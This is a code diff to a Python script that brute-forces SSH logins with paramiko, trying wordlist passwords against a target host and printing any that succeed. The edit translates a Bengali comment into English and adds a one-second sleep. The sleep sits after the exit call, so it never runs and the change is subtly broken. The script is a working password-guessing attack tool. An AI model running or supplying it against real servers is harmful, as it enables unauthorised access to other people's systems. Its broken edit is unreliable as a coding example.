@@ -2,6 +2,7 @@
 import paramiko
 import argparse
 import sys
+import time
 
 def try_ssh_login(ip, username, password):
     """Attempts to login via SSH with the given credentials."""
@@ -9,7 +10,7 @@ def try_ssh_login(ip, username, password):
     ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
     
     try:
-        # 3 সেকেন্ডের টাইমআউট দিচ্ছি যাতে স্ক্রিপ্ট হ্যাং না করে
+        # 3 second timeout for the connection attempt
         ssh.connect(ip, port=22, username=username, password=password, timeout=3)
         return True
     except paramiko.AuthenticationException:
@@ -46,6 +47,7 @@ def main():
         if try_ssh_login(args.target, args.user, password):
             print(f"\n[+] SUCCESS! Password found for '{args.user}': {password}")
             sys.exit(0)
+            time.sleep(1)
             
     print("\n[-] No valid password found in the wordlist.")
 
